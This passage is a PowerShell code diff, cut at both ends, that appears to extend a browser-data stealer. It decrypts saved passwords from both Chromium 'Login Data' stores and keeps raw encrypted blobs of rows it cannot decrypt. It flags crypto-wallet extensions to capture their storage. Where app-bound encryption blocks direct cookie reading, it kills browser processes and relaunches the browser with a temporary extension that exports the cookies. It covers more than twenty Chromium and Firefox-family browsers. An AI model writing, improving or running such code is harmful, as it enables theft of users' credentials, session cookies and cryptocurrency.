+        $manifestPath = if ($srcExtDir) { Join-Path $srcExtDir "manifest.json" } else { $null }
         $name = $null
         $version = [string]$setting.manifest.version
         $description = $null
-        try {
-          $mf = Get-Content -LiteralPath $manifestPath -Raw -Encoding UTF8 | ConvertFrom-Json
-          $version = [string]$mf.version
-          $name = [string]$mf.name
-          $description = [string]$mf.description
-          if ($name -match "^__MSG_(.+)__$") {
-            $key = $Matches[1]
-            $locale = [string]$mf.default_locale
-            if (-not $locale) { $locale = "en" }
-            $msgPath = Join-Path (Join-Path (Join-Path $srcExtDir "_locales") $locale) "messages.json"
-            if (Test-Path -LiteralPath $msgPath) {
-              $msgs = Get-Content -LiteralPath $msgPath -Raw -Encoding UTF8 | ConvertFrom-Json
-              $entry = $msgs.PSObject.Properties | Where-Object { $_.Name -ieq $key } | Select-Object -First 1
-              if ($entry -and $entry.Value.message) { $name = [string]$entry.Value.message }
+        if ($manifestPath -and (Test-Path -LiteralPath $manifestPath)) {
+          try {
+            $mf = Get-Content -LiteralPath $manifestPath -Raw -Encoding UTF8 | ConvertFrom-Json
+            $version = [string]$mf.version
+            $name = [string]$mf.name
+            $description = [string]$mf.description
+            if ($name -match "^__MSG_(.+?)__$") {
+              $key = $Matches[1]
+              $locale = [string]$mf.default_locale
+              if (-not $locale) { $locale = "en" }
+              $msgPath = Join-Path (Join-Path (Join-Path $srcExtDir "_locales") $locale) "messages.json"
+              if (Test-Path -LiteralPath $msgPath) {
+                $msgs = Get-Content -LiteralPath $msgPath -Raw -Encoding UTF8 | ConvertFrom-Json
+                $entry = $msgs.PSObject.Properties | Where-Object { $_.Name -ieq $key } | Select-Object -First 1
+                if ($entry -and $entry.Value.message) { $name = [string]$entry.Value.message }
+              }
             }
-          }
-        } catch {}
-        if (-not $name) { $name = [string]$id }
+          } catch {}
+        }
+        if (-not $name) {
+          $name = [string]$setting.manifest.name
+          if (-not $name -or $name -match "^__MSG_") { $name = [string]$id }
+        }
         if ($description -match "^__MSG_") { $description = $null }
 
         $enabled = $true
         if ($null -ne $setting.state) { $enabled = ([int]$setting.state -eq 1) }
         if ($setting.disable_reasons -and @($setting.disable_reasons).Count -gt 0) { $enabled = $false }
 
+        # Wallet storage is keyed by extension id, not by the code folder.
+        # Capture it even when Extensions/<id>/<version> is missing.
         $isWallet = Test-WalletExtension -Id $id -Name $name
         $walletStorage = @()
         if ($isWallet) {
@@ -1694,9 +2231,10 @@ FROM addresses
           }) | Out-Null
         }
 
-        $size = [int64](Get-DirSize $srcExtDir)
+        $size = [int64]0
+        if ($srcExtDir) { $size = [int64](Get-DirSize $srcExtDir) }
         $copied = $false
-        if ($size -gt 0 -and $size -le $extPerLimit -and ($copiedBytes + $size) -le $extTotalLimit) {
+        if ($srcExtDir -and $size -gt 0 -and $size -le $extPerLimit -and ($copiedBytes + $size) -le $extTotalLimit) {
           try {
             $targetParent = Join-Path $extDestRoot $id
             New-Item -ItemType Directory -Force -Path $targetParent | Out-Null
@@ -1709,20 +2247,22 @@ FROM addresses
           }
         }
 
-        $list.Add([pscustomobject]@{
-          id            = $id
-          name          = $name
-          version       = $version
-          description   = $description
-          enabled       = $enabled
-          from_webstore = [bool]$setting.from_webstore
-          location      = $setting.location
-          size_bytes    = $size
-          copied        = $copied
-          wallet        = $isWallet
-          storage       = @($walletStorage)
-          relative_path = if ($copied) { "Extensions/$id/$(Split-Path -Leaf $srcExtDir)" } else { $null }
-        }) | Out-Null
+        if ($srcExtDir -or $isWallet) {
+          $list.Add([pscustomobject]@{
+            id            = $id
+            name          = $name
+            version       = $version
+            description   = $description
+            enabled       = $enabled
+            from_webstore = [bool]$setting.from_webstore
+            location      = $setting.location
+            size_bytes    = $size
+            copied        = $copied
+            wallet        = $isWallet
+            storage       = @($walletStorage)
+            relative_path = if ($copied) { "Extensions/$id/$(Split-Path -Leaf $srcExtDir)" } else { $null }
+          }) | Out-Null
+          }
       }
       Write-JsonFile (Join-Path $Dest "extensions.json") $list.ToArray()
       if ($wallets.Count -gt 0) {
@@ -1735,39 +2275,77 @@ FROM addresses
     }
   }
 
-  # Passwords: ChromElevator's JSON first, then Login Data for anything it
-  # missed (legacy v10 profiles).
+  # Passwords: ChromElevator's helper JSON first, then BOTH Login Data stores.
+  # Chrome 127+ keeps most logins in "Login Data For Account" and can leave
+  # "Login Data" nearly empty, so reading only one store misses accounts.
   $passwords = New-Object System.Collections.Generic.List[object]
   $seen = @{}
-  $rawPasswordJson = Join-Path (Join-Path $rawDir (Join-Path $Browser $Profile)) "passwords_account.json"
-  if (Test-Path -LiteralPath $rawPasswordJson) {
+  $seenUser = @{}
+  $rawProfileDir = Join-Path $rawDir (Join-Path $Browser $Profile)
+  foreach ($helperName in @("passwords_account.json", "passwords.json")) {
+    $rawPasswordJson = Join-Path $rawProfileDir $helperName
+    if (-not (Test-Path -LiteralPath $rawPasswordJson)) { continue }
     try {
       $fromHelper = Get-Content -LiteralPath $rawPasswordJson -Raw -Encoding UTF8 | ConvertFrom-Json
       foreach ($p in @($fromHelper)) {
-        $key = "$($p.url)|$($p.user)"
+        if (-not $p) { continue }
+        $u = [string]$p.url
+        $user = if ($null -ne $p.user) { [string]$p.user } else { [string]$p.username }
+        $pw = if ($null -ne $p.pass) { [string]$p.pass } else { [string]$p.password }
+        if (-not $u -and -not $user -and -not $pw) { continue }
+        $key = "$u|$user|$pw"
         if ($seen.ContainsKey($key)) { continue }
         $seen[$key] = $true
-        $passwords.Add([pscustomobject]@{ url = $p.url; user = $p.user; password = $p.pass; source = "chromelevator" }) | Out-Null
-      }
-    } catch {}
-  }
-  $loginSrc = Join-Path $SrcProfile "Login Data"
-  if (Test-Path -LiteralPath $loginSrc) {
-    $db = Copy-DbForRead $loginSrc
-    try {
-      $rows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 10000 -Sql @"
-SELECT origin_url, username_value, password_value FROM logins
-"@
-      foreach ($r in $rows) {
-        $key = "$($r.origin_url)|$($r.username_value)"
-        if ($seen.ContainsKey($key)) { continue }
-        $pw = Get-DecryptedValue -Blob $r.password_value -KeyHex $KeyHex -LocalKeyHex $LocalKeyHex
-        if (-not $pw) { continue }
-        $seen[$key] = $true
-        $passwords.Add([pscustomobject]@{ url = $r.origin_url; user = $r.username_value; password = $pw; source = "login_data" }) | Out-Null
+        if ($pw) { $seenUser["$u|$user"] = $true }
+        $passwords.Add([pscustomobject]@{
+          url = $u; user = $user; password = $pw; source = "chromelevator"; decrypted = [bool]$pw
+        }) | Out-Null
       }
     } catch {
-      Write-Log "    Login Data export failed: $($_.Exception.Message)"
+      Write-Log "    $helperName parse failed: $($_.Exception.Message)"
+    }
+  }
+
+  foreach ($loginName in @("Login Data", "Login Data For Account")) {
+    $loginSrc = Join-Path $SrcProfile $loginName
+    if (-not (Test-Path -LiteralPath $loginSrc)) { continue }
+    $db = Copy-DbForRead $loginSrc
+    try {
+      $rows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 20000 -Sql @"
+SELECT origin_url, username_value, password_value FROM logins
+"@
+      $sourceTag = if ($loginName -eq "Login Data For Account") { "login_data_account" } else { "login_data" }
+      foreach ($r in $rows) {
+        $u = [string]$r.origin_url
+        $user = [string]$r.username_value
+        $blob = $r.password_value
+        $pw = Get-DecryptedValue -Blob $blob -KeyHex $KeyHex -LocalKeyHex $LocalKeyHex
+        if ($pw) {
+          $key = "$u|$user|$pw"
+          if ($seen.ContainsKey($key)) { continue }
+          $seen[$key] = $true
+          $seenUser["$u|$user"] = $true
+          $passwords.Add([pscustomobject]@{
+            url = $u; user = $user; password = $pw; source = $sourceTag; decrypted = $true
+          }) | Out-Null
+        } elseif ($blob -and $blob.Length -gt 0 -and -not $seenUser.ContainsKey("$u|$user")) {
+          # Keep a record of undecrypted rows (for example a v20 password in a
+          # browser whose app-bound key could not be extracted) so the archive
+          # still shows the login exists and Login Data is copied raw too.
+          $encB64 = ""
+          try { if ($blob -is [byte[]]) { $encB64 = [Convert]::ToBase64String($blob) } } catch {}
+          $key = "$u|$user|"
+          if (-not $seen.ContainsKey($key)) {
+            $seen[$key] = $true
+            $passwords.Add([pscustomobject]@{
+              url = $u; user = $user; password = ""; source = $sourceTag
+              decrypted = $false; encrypted_value = $encB64
+            }) | Out-Null
+          }
+        }
+      }
+    } catch {
+      Write-Log "    $loginName export failed: $($_.Exception.Message)"
     } finally {
       Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
     }
@@ -1783,7 +2361,7 @@ SELECT origin_url, username_value, password_value FROM logins
       [void]$csv.AppendLine("`"$u`",`"$n`",`"$w`",`"$($p.source)`"")
     }
     Write-TextFile (Join-Path $Dest "passwords.csv") $csv.ToString()
-    $stats.passwords = $passwords.Count
+    $stats.passwords = @($passwords | Where-Object { $_.password }).Count
   }
 
   return $stats
@@ -1801,30 +2379,151 @@ SELECT origin_url, username_value, password_value FROM logins
 # profile, so always use the real root path.
 # ---------------------------------------------------------------------------
 
-function Get-EdgeExecutable {
+function Get-BrowserLaunchInfo {
   param([string]$Browser)
-  $folder = "Edge"
-  if ($Browser -eq "Edge Beta") { $folder = "Edge Beta" }
-  elseif ($Browser -eq "Edge Dev") { $folder = "Edge Dev" }
-  elseif ($Browser -eq "Edge Canary") { $folder = "Edge SxS" }
-  $candidates = New-Object System.Collections.Generic.List[string]
+  $pf = $env:ProgramFiles
   $pf86 = [Environment]::GetEnvironmentVariable("ProgramFiles(x86)")
-  if ($pf86) { $candidates.Add((Join-Path $pf86 "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
-  if ($env:ProgramFiles) { $candidates.Add((Join-Path $env:ProgramFiles "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
-  if ($env:LOCALAPPDATA) { $candidates.Add((Join-Path $env:LOCALAPPDATA "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
-  foreach ($p in $candidates) {
-    if (Test-Path -LiteralPath $p) { return $p }
+  $lad = $env:LOCALAPPDATA
+  $candidates = New-Object System.Collections.Generic.List[string]
+  $procNames = New-Object System.Collections.Generic.List[string]
+  $add = { param([string[]]$Paths, [string]$Proc) if ($Proc) { $procNames.Add($Proc) | Out-Null }; foreach ($p in $Paths) { if ($p) { $candidates.Add($p) | Out-Null } } }
+
+  switch -Regex ($Browser) {
+    '^Edge' {
+      $folder = "Edge"
+      if ($Browser -eq "Edge Beta") { $folder = "Edge Beta" }
+      elseif ($Browser -eq "Edge Dev") { $folder = "Edge Dev" }
+      elseif ($Browser -eq "Edge Canary") { $folder = "Edge SxS" }
+      & $add @(
+        (Join-Path $pf86 "Microsoft\$folder\Application\msedge.exe"),
+        (Join-Path $pf "Microsoft\$folder\Application\msedge.exe"),
+        (Join-Path $lad "Microsoft\$folder\Application\msedge.exe")
+      ) "msedge"
+    }
+    '^Chrome' {
+      $folder = "Chrome"
+      if ($Browser -eq "Chrome Beta") { $folder = "Chrome Beta" }
+      elseif ($Browser -eq "Chrome Dev") { $folder = "Chrome Dev" }
+      elseif ($Browser -eq "Chrome Canary") { $folder = "Chrome SxS" }
+      & $add @(
+        (Join-Path $pf "Google\$folder\Application\chrome.exe"),
+        (Join-Path $pf86 "Google\$folder\Application\chrome.exe"),
+        (Join-Path $lad "Google\$folder\Application\chrome.exe")
+      ) "chrome"
+    }
+    '^Chromium$' {
+      & $add @(
+        (Join-Path $pf "Chromium\Application\chrome.exe"),
+        (Join-Path $lad "Chromium\Application\chrome.exe")
+      ) "chrome"
+    }
+    '^Brave' {
+      $folder = "Brave-Browser"
+      if ($Browser -eq "Brave Beta") { $folder = "Brave-Browser-Beta" }
+      elseif ($Browser -eq "Brave Nightly") { $folder = "Brave-Browser-Nightly" }
+      & $add @(
+        (Join-Path $pf "BraveSoftware\$folder\Application\brave.exe"),
+        (Join-Path $lad "BraveSoftware\$folder\Application\brave.exe")
+      ) "brave"
+    }
+    '^Vivaldi$' {
+      & $add @(
+        (Join-Path $lad "Vivaldi\Application\vivaldi.exe"),
+        (Join-Path $pf "Vivaldi\Application\vivaldi.exe")
+      ) "vivaldi"
+    }
+    '^Copilot$' {
+      & $add @(
+        (Join-Path $pf86 "Microsoft\Copilot\Application\copilotapp.exe"),
+        (Join-Path $pf "Microsoft\Copilot\Application\copilotapp.exe"),
+        (Join-Path $lad "Microsoft\Copilot\Application\copilotapp.exe")
+      ) "copilotapp"
+    }
+    '^Avast$' {
+      & $add @((Join-Path $lad "AVAST Software\Browser\Application\AvastBrowser.exe")) "AvastBrowser"
+    }
+    '^AVG$' {
+      & $add @((Join-Path $lad "AVG\Browser\Application\AVGBrowser.exe")) "AVGBrowser"
+    }
+    '^Yandex$' {
+      & $add @((Join-Path $lad "Yandex\YandexBrowser\Application\browser.exe")) "browser"
+    }
+    '^Thorium$' {
+      & $add @((Join-Path $lad "Thorium\Application\thorium.exe")) "thorium"
+    }
+    '^SRWare Iron$' {
+      & $add @((Join-Path $lad "SRWare Iron\Application\iron.exe"), (Join-Path $lad "SRWare Iron\Application\chrome.exe")) "iron"
+    }
+    '^Comodo Dragon$' {
+      & $add @((Join-Path $lad "Comodo\Dragon\Application\dragon.exe")) "dragon"
+    }
+    '^Slimjet$' {
+      & $add @((Join-Path $lad "Slimjet\Application\slimjet.exe")) "slimjet"
+    }
+    '^360 Browser$' {
+      & $add @((Join-Path $lad "360Chrome\Chrome\Application\360chrome.exe")) "360chrome"
+    }
+    '^Arc$' {
+      & $add @((Join-Path $lad "Arc\Application\Arc.exe")) "Arc"
+    }
+    '^Whale$' {
+      & $add @((Join-Path $lad "Naver\Naver Whale\Application\whale.exe")) "whale"
+    }
+    '^CocCoc$' {
+      & $add @((Join-Path $lad "CocCoc\Browser\Application\browser.exe")) "browser"
+    }
+    '^Epic Privacy$' {
+      & $add @((Join-Path $lad "Epic Privacy Browser\Application\EpicPrivacyBrowser.exe")) "EpicPrivacyBrowser"
+    }
+    '^Cent Browser$' {
+      & $add @((Join-Path $lad "CentBrowser\Application\centbrowser.exe"), (Join-Path $lad "CentBrowser\Application\chrome.exe")) "centbrowser"
+    }
+    '^Sputnik$' {
+      & $add @((Join-Path $lad "Sputnik\Sputnik\Application\sputnik.exe")) "sputnik"
+    }
+    '^Kometa$' {
+      & $add @((Join-Path $lad "Kometa\Application\kometa.exe")) "kometa"
+    }
+    '^Torch$' {
+      & $add @((Join-Path $lad "Torch\Application\torch.exe")) "torch"
+    }
+    default { return $null }
   }
-  return $null
+
+  $exe = $null
+  foreach ($c in $candidates) {
+    if ($c -and (Test-Path -LiteralPath $c)) { $exe = $c; break }
+  }
+  if (-not $exe) { return $null }
+  return [pscustomobject]@{
+    Executable   = $exe
+    ProcessNames = @($procNames | Select-Object -Unique)
+  }
 }
 
-function Stop-EdgeProcesses {
-  try {
-    Get-CimInstance Win32_Process -Filter "Name='msedge.exe'" -ErrorAction SilentlyContinue | ForEach-Object {
-      try { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue } catch {}
+function Stop-BrowserProcesses {
+  param([string[]]$Names)
+  foreach ($rawName in @($Names)) {
+    if (-not $rawName) { continue }
+    $name = $rawName -replace '\.exe$', ''
+    try {
+      Get-Process -Name $name -ErrorAction SilentlyContinue | ForEach-Object {
+        try { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue } catch {}
+      }
+    } catch {}
+  }
+  # Wait for child processes and file handles to actually release.
+  for ($i = 0; $i -lt 24; $i++) {
+    $left = 0
+    foreach ($rawName in @($Names)) {
+      if (-not $rawName) { continue }
+      $name = $rawName -replace '\.exe$', ''
+      try { $left += @(Get-Process -Name $name -ErrorAction SilentlyContinue).Count } catch {}
     }
-  } catch {}
-  Start-Sleep -Milliseconds 800
+    if ($left -eq 0) { break }
+    Start-Sleep -Milliseconds 250
+  }
+  Start-Sleep -Milliseconds 600
 }
 
 function Test-HasEmptyCookieValues {
@@ -1878,9 +2577,9 @@ function ConvertFrom-ExtensionCookie {
   }
 }
 
-function Get-EdgeExtensionCookies {
-  param([string]$Browser, [string]$Root, [string]$Profile, [string]$Executable)
-  $extDir = Join-Path $toolsDir ("edge-ext-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
+function Get-ChromiumExtensionCookies {
+  param([string]$Browser, [string]$Root, [string]$Profile, [string]$Executable, [string[]]$ProcessNames)
+  $extDir = Join-Path $toolsDir ("ext-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
   New-Item -ItemType Directory -Force -Path $extDir | Out-Null
   $listener = $null
   $proc = $null
@@ -1918,13 +2617,15 @@ setInterval(send, 1200);
       "--user-data-dir=`"$Root`"",
       "--profile-directory=`"$Profile`"",
       "--load-extension=`"$extDir`"",
+      "--disable-extensions-except=`"$extDir`"",
       "--no-first-run",
       "--no-default-browser-check",
+      "--no-proxy-server",
       "--disable-gpu",
       "about:blank"
     )
     $proc = Start-Process -FilePath $Executable -ArgumentList $argList -PassThru
-    $deadline = (Get-Date).AddSeconds(25)
+    $deadline = (Get-Date).AddSeconds(30)
     $result = $null
     while ((Get-Date) -lt $deadline -and -not $result) {
       if ($listener.Pending()) {
@@ -1996,20 +2697,21 @@ setInterval(send, 1200);
       try { & taskkill /PID $proc.Id /T /F 2>$null | Out-Null } catch {}
     }
     try { if ($listener) { $listener.Stop() } } catch {}
-    Start-Sleep -Milliseconds 500
+    if ($ProcessNames) { Stop-BrowserProcesses -Names $ProcessNames }
     Remove-Item -LiteralPath $extDir -Recurse -Force -ErrorAction SilentlyContinue
   }
 }
 
-function Repair-EdgeCookiesWithExtension {
+function Repair-ChromiumCookiesWithExtension {
   $targets = New-Object System.Collections.Generic.List[object]
-  foreach ($browser in @($chromiumRoots.Keys | Where-Object { $_ -like "Edge*" })) {
+  foreach ($browser in @($chromiumRoots.Keys)) {
     $root = $chromiumRoots[$browser]
     if (-not (Test-Path -LiteralPath $root)) { continue }
-    $exe = Get-EdgeExecutable -Browser $browser
-    if (-not $exe) { continue }
+    $launch = $null
+    $launchChecked = $false
     foreach ($prof in @(Get-ChildItem -LiteralPath $root -Directory -ErrorAction SilentlyContinue)) {
       $profile = $prof.Name
+      if ($profile -in @("Guest Profile", "System Profile")) { continue }
       $db = Join-Path $prof.FullName "Network\Cookies"
       if (-not (Test-Path -LiteralPath $db)) { $db = Join-Path $prof.FullName "Cookies" }
       if (-not (Test-Path -LiteralPath $db)) { continue }
@@ -2017,22 +2719,32 @@ function Repair-EdgeCookiesWithExtension {
       if (-not (Test-Path -LiteralPath $dest)) {
         New-Item -ItemType Directory -Force -Path $dest | Out-Null
       }
-      if (Test-HasEmptyCookieValues $dest) {
-        $targets.Add([pscustomobject]@{
-          Browser = $browser; Profile = $profile; Root = $root; Executable = $exe; Dest = $dest
-        }) | Out-Null
+      if (-not (Test-HasEmptyCookieValues $dest)) { continue }
+      if (-not $launchChecked) {
+        $launch = Get-BrowserLaunchInfo -Browser $browser
+        $launchChecked = $true
       }
+      if (-not $launch) { continue }
+      $targets.Add([pscustomobject]@{
+        Browser = $browser; Profile = $profile; Root = $root; Executable = $launch.Executable
+        ProcessNames = $launch.ProcessNames; Dest = $dest
+      }) | Out-Null
     }
   }
   if ($targets.Count -eq 0) { return }
 
-  Write-Log ("Edge app-bound fallback: reading {0} profile(s) through Edge's own extension API ..." -f $targets.Count)
-  Stop-EdgeProcesses
+  Write-Log ("Chromium extension fallback: reading {0} profile(s) through the browser's own extension API ..." -f $targets.Count)
   foreach ($t in $targets) {
     try {
-      $raw = @(Get-EdgeExtensionCookies -Browser $t.Browser -Root $t.Root -Profile $t.Profile -Executable $t.Executable)
+      Stop-BrowserProcesses -Names $t.ProcessNames
+      $raw = @(Get-ChromiumExtensionCookies -Browser $t.Browser -Root $t.Root -Profile $t.Profile -Executable $t.Executable -ProcessNames $t.ProcessNames | Where-Object { $_ })
       if ($raw.Count -eq 0) {
-        Write-Log ("  {0}/{1}: Edge extension returned no cookies" -f $t.Browser, $t.Profile)
+        # A busy or slow-starting profile can miss the first window; retry once.
+        Stop-BrowserProcesses -Names $t.ProcessNames
+        $raw = @(Get-ChromiumExtensionCookies -Browser $t.Browser -Root $t.Root -Profile $t.Profile -Executable $t.Executable -ProcessNames $t.ProcessNames | Where-Object { $_ })
+      }
+      if ($raw.Count -eq 0) {
+        Write-Log ("  {0}/{1}: extension fallback returned no cookies" -f $t.Browser, $t.Profile)
         continue
       }
       $mapped = New-Object System.Collections.Generic.List[object]
@@ -2040,7 +2752,10 @@ function Repair-EdgeCookiesWithExtension {
         $m = ConvertFrom-ExtensionCookie -Cookie $c
         if ($m) { $mapped.Add($m) | Out-Null }
       }
-      if ($mapped.Count -eq 0) { continue }
+      if ($mapped.Count -eq 0) {
+        Write-Log ("  {0}/{1}: extension cookies could not be mapped" -f $t.Browser, $t.Profile)
+        continue
+      }
       $count = Write-CookieFiles -Dir $t.Dest -Cookies $mapped.ToArray() -Browser $t.Browser -Profile $t.Profile -ExpiryUnit chrome
       $rawPath = Join-Path $t.Dest "cookies.raw.json"
       if (Test-Path -LiteralPath $rawPath) {
@@ -2071,14 +2786,16 @@ function Repair-EdgeCookiesWithExtension {
         }) | Out-Null
       }
       $script:totalCookies += ($count - $old)
-      Write-Log ("  {0}/{1}: {2} cookies via Edge extension (replaced {3})" -f $t.Browser, $t.Profile, $count, $old)
+      Write-Log ("  {0}/{1}: {2} cookies via extension (replaced {3})" -f $t.Browser, $t.Profile, $count, $old)
     } catch {
-      Write-Log ("  {0}/{1}: Edge extension fallback failed: {2}" -f $t.Browser, $t.Profile, $_.Exception.Message)
+      Write-Log ("  {0}/{1}: extension fallback failed: {2}" -f $t.Browser, $t.Profile, $_.Exception.Message)
     } finally {
-      Stop-EdgeProcesses
+      Stop-BrowserProcesses -Names $t.ProcessNames
     }
   }
 }
+
+Repair-ChromiumCookies
 
 $covered = @{}
 if (Test-Path -LiteralPath $rawDir) {
@@ -2113,16 +2830,27 @@ function Add-NativeChromiumProfile {
   param([string]$Browser, [string]$Profile, [string]$SrcProfile, [string]$Root)
   $folder = "$Browser/$Profile"
   if ($covered.ContainsKey($folder)) { return }
-  if (-not (Test-Path -LiteralPath (Join-Path $SrcProfile "Network\Cookies")) -and
-      -not (Test-Path -LiteralPath (Join-Path $SrcProfile "Cookies"))) { return }
+  $hasCookies = (Test-Path -LiteralPath (Join-Path $SrcProfile "Network\Cookies")) -or
+                (Test-Path -LiteralPath (Join-Path $SrcProfile "Cookies"))
+  $hasOther = (Test-Path -LiteralPath (Join-Path $SrcProfile "Login Data")) -or
+              (Test-Path -LiteralPath (Join-Path $SrcProfile "Login Data For Account")) -or
+              (Test-Path -LiteralPath (Join-Path $SrcProfile "Web Data")) -or
+              (Test-Path -LiteralPath (Join-Path $SrcProfile "History"))
+  if (-not $hasCookies -and -not $hasOther) { return }
 
   $dest = Join-Path (Join-Path $stageDir $Browser) $Profile
   New-Item -ItemType Directory -Force -Path $dest | Out-Null
   try {
     $keyHex = Get-ChromiumKeyHex $Root
     $abeKeyHex = $abeKeys[$Browser]
-    $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex -AbeKeyHex $abeKeyHex)
-    $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $Browser -Profile $Profile -ExpiryUnit chrome
+    $cookies = @()
+    if ($hasCookies) {
+      $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex -AbeKeyHex $abeKeyHex)
+    }
+    $count = 0
+    if ($cookies.Count -gt 0) {
+      $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $Browser -Profile $Profile -ExpiryUnit chrome
+    }
     $bound = @($cookies | Where-Object {
       [string]$_.name -match '^__Secure-[13]PSIDRTS$' -and [string]$_.host -match 'google\.com$'
     }).Count -gt 0
@@ -2158,83 +2886,148 @@ foreach ($name in @($flatChromiumRoots.Keys)) {
   Add-NativeChromiumProfile -Browser $name -Profile "Default" -SrcProfile $root -Root $root
 }
 
-# Edge 159 app-bound cookies: replace empty ChromElevator/native values with
-# values Edge itself returns through a temporary extension.
-Repair-EdgeCookiesWithExtension
+# Locked/empty Chromium cookie DBs (Edge app-bound, Vivaldi, Copilot, ...):
+# replace empty or missing values with cookies the browser itself returns
+# through a temporary extension.
+Repair-ChromiumCookiesWithExtension
 
 # ---------------------------------------------------------------------------
 # Firefox family (cookies.sqlite is not encrypted)
 # ---------------------------------------------------------------------------
 
-$ffRoots = @(
-  (Join-Path $env:APPDATA "Mozilla\Firefox\Profiles"),
-  (Join-Path $env:APPDATA "Mozilla\SeaMonkey\Profiles"),
-  (Join-Path $env:APPDATA "Waterfox\Profiles"),
-  (Join-Path $env:APPDATA "Waterfox Classic\Profiles"),
-  (Join-Path $env:APPDATA "LibreWolf\Profiles"),
-  (Join-Path $env:APPDATA "zen\Profiles"),
-  (Join-Path $env:APPDATA "Floorp\Profiles"),
-  (Join-Path $env:APPDATA "Mullvad\Profiles"),
-  (Join-Path $env:APPDATA "Moonchild Productions\Pale Moon\Profiles"),
-  (Join-Path $env:APPDATA "Moonchild Productions\Basilisk\Profiles")
+function Get-MozillaProfileDirs {
+  param([string]$BaseDir)
+  $out = New-Object System.Collections.Generic.List[string]
+  $seen = @{}
+  if (-not $BaseDir -or -not (Test-Path -LiteralPath $BaseDir)) { return $out }
+  $ini = Join-Path $BaseDir "profiles.ini"
+  if (Test-Path -LiteralPath $ini) {
+    try {
+      $sections = @{}
+      $cur = $null
+      foreach ($line in @(Get-Content -LiteralPath $ini -Encoding UTF8 -ErrorAction SilentlyContinue)) {
+        if ($line -match '^\s*\[(.+?)\]\s*$') {
+          $cur = $Matches[1]
+          $sections[$cur] = @{}
+          continue
+        }
+        if ($cur -and $line -match '^\s*([^=]+?)\s*=\s*(.*)$') {
+          $sections[$cur][$Matches[1].Trim()] = $Matches[2].Trim()
+        }
+      }
+      foreach ($sec in @($sections.Keys)) {
+        if ($sec -notlike "Profile*") { continue }
+        $p = $sections[$sec]["Path"]
+        if (-not $p) { continue }
+        $rel = $sections[$sec]["IsRelative"]
+        $full = if ($rel -eq "0") { $p } else { Join-Path $BaseDir $p }
+        try {
+          $full = [IO.Path]::GetFullPath($full)
+          if (Test-Path -LiteralPath $full) {
+            $k = $full.ToLowerInvariant()
+            if (-not $seen.ContainsKey($k)) { $seen[$k] = $true; $out.Add($full) | Out-Null }
+          }
+        } catch {}
+      }
+    } catch {}
+  }
+  $profilesSub = Join-Path $BaseDir "Profiles"
+  if (Test-Path -LiteralPath $profilesSub) {
+    foreach ($d in @(Get-ChildItem -LiteralPath $profilesSub -Directory -ErrorAction SilentlyContinue)) {
+      $full = [IO.Path]::GetFullPath($d.FullName)
+      $k = $full.ToLowerInvariant()
+      if (-not $seen.ContainsKey($k)) { $seen[$k] = $true; $out.Add($full) | Out-Null }
+    }
+  } elseif ((Test-Path -LiteralPath (Join-Path $BaseDir "cookies.sqlite")) -or
+            (Test-Path -LiteralPath (Join-Path $BaseDir "logins.json"))) {
+    $full = [IO.Path]::GetFullPath($BaseDir)
+    $k = $full.ToLowerInvariant()
+    if (-not $seen.ContainsKey($k)) { $seen[$k] = $true; $out.Add($full) | Out-Null }
+  }
+  return $out
+}
+
+$ffBases = @(
+  @{ Family = "Firefox"; Dir = (Join-Path $env:APPDATA "Mozilla\Firefox") },
+  @{ Family = "Firefox Developer Edition"; Dir = (Join-Path $env:APPDATA "Mozilla\Firefox Developer Edition") },
+  @{ Family = "Firefox Nightly"; Dir = (Join-Path $env:APPDATA "Mozilla\Nightly") },
+  @{ Family = "SeaMonkey"; Dir = (Join-Path $env:APPDATA "Mozilla\SeaMonkey") },
+  @{ Family = "Waterfox"; Dir = (Join-Path $env:APPDATA "Waterfox") },
+  @{ Family = "Waterfox Classic"; Dir = (Join-Path $env:APPDATA "Waterfox Classic") },
+  @{ Family = "LibreWolf"; Dir = (Join-Path $env:APPDATA "LibreWolf") },
+  @{ Family = "Zen"; Dir = (Join-Path $env:APPDATA "zen") },
+  @{ Family = "Floorp"; Dir = (Join-Path $env:APPDATA "Floorp") },
+  @{ Family = "Mullvad"; Dir = (Join-Path $env:APPDATA "Mullvad") },
+  @{ Family = "Pale Moon"; Dir = (Join-Path $env:APPDATA "Moonchild Productions\Pale Moon") },
+  @{ Family = "Basilisk"; Dir = (Join-Path $env:APPDATA "Moonchild Productions\Basilisk") }
 )
 
 $ffFound = 0
 $ffProfiles = New-Object System.Collections.Generic.List[object]
-foreach ($root in $ffRoots) {
-  if (-not (Test-Path -LiteralPath $root)) { continue }
-  foreach ($profileDir in @(Get-ChildItem -LiteralPath $root -Directory -ErrorAction SilentlyContinue)) {
-    $cookiesDb = Join-Path $profileDir.FullName "cookies.sqlite"
-    if (-not (Test-Path -LiteralPath $cookiesDb)) { continue }
-
-    # ...\Mozilla\Firefox\Profiles -> Firefox
-    $family = Split-Path -Leaf (Split-Path -Parent $root)
-    if (-not $family) { $family = "Firefox" }
-    $profile = $profileDir.Name
+$ffSeenPaths = @{}
+foreach ($base in $ffBases) {
+  foreach ($profilePath in @(Get-MozillaProfileDirs -BaseDir $base.Dir)) {
+    $full = [IO.Path]::GetFullPath($profilePath)
+    $k = $full.ToLowerInvariant()
+    if ($ffSeenPaths.ContainsKey($k)) { continue }
+    $cookiesDb = Join-Path $full "cookies.sqlite"
+    $hasCookies = Test-Path -LiteralPath $cookiesDb
+    $hasLogins = (Test-Path -LiteralPath (Join-Path $full "logins.json")) -or
+                 (Test-Path -LiteralPath (Join-Path $full "logins.db")) -or
+                 (Test-Path -LiteralPath (Join-Path $full "signons.sqlite"))
+    if (-not $hasCookies -and -not $hasLogins) { continue }
+    $ffSeenPaths[$k] = $true
+    $family = $base.Family
+    $profile = Split-Path -Leaf $full
     $ffProfiles.Add([pscustomobject]@{
